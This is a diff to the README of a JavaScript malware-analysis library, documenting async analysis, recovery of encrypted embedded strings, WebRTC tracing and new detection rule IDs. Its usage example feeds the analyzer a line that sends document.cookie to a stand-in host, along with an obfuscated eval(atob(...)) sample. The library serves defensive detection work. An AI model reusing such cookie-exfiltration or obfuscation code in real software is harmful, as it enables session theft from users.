@@ -24,7 +24,7 @@ Unresolved dynamic code and decoded layers that fail to parse add a diagnostic a
 ```js
 import { analyze, deobfuscate, beautify, formatReadable, decodeStaticStrings, extractIndicators, defang, RULES } from 'jsdecoder';
 
-const report = analyze("fetch('https://example.test/upload', { body: document.cookie });");
+const report = await analyze("fetch('https://example.test/upload', { body: document.cookie });");
 console.log(report.risk, report.verdict.confidence, report.findings);
 
 const { code, layers } = deobfuscate('window["ev" + "al"](atob("YWxlcnQoMSk="))');
@@ -34,7 +34,7 @@ const decoded = decodeStaticStrings("const payload='SGVsbG8gZnJvbSBzdGF0aWMgZGF0
 console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 ```
 
-`analyze(source, { maxSourceBytes })` returns a JSON-serializable report. The default source limit is 2 MiB measured as UTF-8 bytes.
+`await analyze(source, { maxSourceBytes })` returns a JSON-serializable report. The default source limit is 2 MiB measured as UTF-8 bytes. This API is asynchronous so it can use Web Crypto; `analyzeSync()` preserves synchronous analysis without embedded-string decryption.
 
 | Field | Contents |
 | --- | --- |
@@ -45,21 +45,28 @@ console.log(defang('https://evil.example/x')); // hxxps://evil[.]example/x
 | `indicators` | `urls`, `websocketUrls`, `domains`, `ipAddresses`, taken from the source, the deobfuscated code and every layer. |
 | `input` | `{ kind: 'javascript' \| 'html' \| 'javascript-url', scripts, externalScripts }`, plus `unwrapped` when the text was stored database text: `{ rounds, serialized, cutAtStart, cutAtEnd }`, the levels of escaping undone, whether it holds PHP serialized data, and whether it starts or ends inside a script (which lowers the confidence to `medium`). |
 | `decodedStrings` | Printable UTF-8 candidates from quoted Base64 (including unpadded and URL-safe forms), hexadecimal and fully percent-encoded strings. Each result has an `encoding`, original `value`, `decoded` text and `location`. Short or ambiguous strings may be skipped or misidentified. |
+| `decryptedStrings` | Authenticated plaintext recovered from supported encrypted strings, with the property name and source offsets. |
 | `metadata` | `sourceBytes`, `parsed` (`false` when any script could not be parsed, so no rules ran on it), `diagnostics`. |
 
 `formatReadable(deobfuscated, inputKind)` formats the readable code and every layer for people to read and returns a new object; pass `report.deobfuscated` and `report.input.kind`. JavaScript and JavaScript URLs are formatted as a single program. For HTML and PHP reports, `deobfuscated.scripts` records each extracted script's `start`, exclusive `end` and handler flag `body` in the displayed code. Each script is formatted independently and the ranges are updated. Without these ranges the combined display is left alone. Each formatted piece is parsed again the way the analyzer reads it, and also as a classic script whenever the original is one (as a browser or `eval` would run it), and kept only if it means the same both ways; a piece that does not parse, or would read differently, is left as it was. The analysis is untouched. It formats in-process, and the formatter can take far longer than the analysis on crafted input, so for untrusted input run it in a worker you can end, as the CLI does.
 
 `RULES` is the rule table itself (`severity`, `points`, `category`, `title`, `description`, `example`), exported so that documentation and interfaces can be generated from it.
 
+`analyze()` automatically recovers authenticated embedded strings in the supported PBKDF2-SHA256 (100,000 iterations) and AES-256-GCM format without executing the input. It follows statically resolved object properties in JavaScript, HTML scripts and unwrapped stored text, and maps their positions back to the supplied input. Scripts are examined separately. Unsupported formats and strings whose authentication fails are omitted. Work is bounded to 16 candidates of at most 256 KiB each and 512 scripts per report; reaching a limit lowers confidence. `await decryptEmbeddedStrings(source)` and `jsdecoder decrypt sample.js --json` expose the JavaScript-only step separately.
+
+When a WebSocket constructor combines constant URL pieces with an authenticated string passed to a recognized decryption method, `analyze()` also reconstructs the endpoint in `urls` and `websocketUrls`. Unresolved pieces or reassigned properties are not guessed.
+
 ### Finding IDs
 
 | Category | IDs |
 | --- | --- |
-| Execution | `remote-code-execution-chain` (the only critical one: a WebSocket message handler that reaches an execution sink), `dynamic-code-execution`, `script-injection`, `hidden-script-source`, `hidden-frame`, `dom-injection`, `remote-import`, `blob-code-execution` |
-| Data theft | `data-exfiltration`, `form-capture`, `keystroke-capture`, `clipboard-access`, `clipboard-hijack`, `sensitive-browser-data` |
-| Network | `websocket`, `network-request`, `redirect`, `hidden-redirect`, `meta-refresh-redirect` |
+| Execution | `remote-code-execution-chain` (WebSocket handler reaches an execution sink), `webrtc-code-execution` (WebRTC message data reaches an execution sink), `dynamic-code-execution`, `script-nonce-reuse`, `script-injection`, `hidden-script-source`, `hidden-frame`, `dom-injection`, `remote-import`, `blob-code-execution` |
+| Data theft | `payment-form-skimmer`, `data-exfiltration`, `form-capture`, `keystroke-capture`, `clipboard-access`, `clipboard-hijack`, `sensitive-browser-data` |
+| Network | `websocket`, `webrtc`, `network-request`, `redirect`, `hidden-redirect`, `meta-refresh-redirect` |
 | Abuse | `wallet-interaction`, `crypto-mining` |
 | Evasion | `visitor-targeting`, `anti-debugging`, `fingerprinting`, `obfuscation`, `opaque-code` |
+
+The WebRTC trace follows data-channel message data through variables, array buffers, selected transformations including Blob/Response streams, promise callbacks and function arguments. It is a bounded, flow-insensitive static approximation: it does not prove that callbacks execute or branches are reachable, and unsupported transformations or channel setup may be missed.
 
 ## Emulation
 
@@ -81,7 +88,7 @@ How it is kept safe:
 - **Limits.** Two seconds of run time, 64 MiB of memory growth (the host refuses to enlarge the interpreter's memory past that), a bounded stack, 500 recorded actions. Every run gets a fresh interpreter instance.
 - **A worker you can end.** The interpreter checks its deadline only between interpreted steps, so a single long native operation could overrun it. The ones tried (a backtracking regular expression, sorting a million numbers) were stopped on time, so this is a backstop that no test has triggered. The CLI runs the interpreter in a worker thread and the page in a Web Worker, and each ends that worker from outside if it stops answering (`emulation.stopped` is then `killed`). If you call `emulate()` from your own code, do the same.
 
-`analyze()` is unchanged and stays purely static. `emulate` is not exported from the main entry point, so importing `jsdecoder` does not load the interpreter.
+`analyze()` remains purely static and now returns a promise; `analyzeSync()` retains the synchronous static API without decryption. `emulate` is not exported from the main entry point, so importing `jsdecoder` does not load the interpreter.
 
 `emulation.stopped` is `completed`, `timeout`, `memory`, `limit` (callbacks were still queued, or had been dropped, when the run was ended), `error` (the sample threw; the message is in `diagnostics`) or `killed`. Anything but `completed` adds a reason to the verdict and means later behaviour was not seen.
 
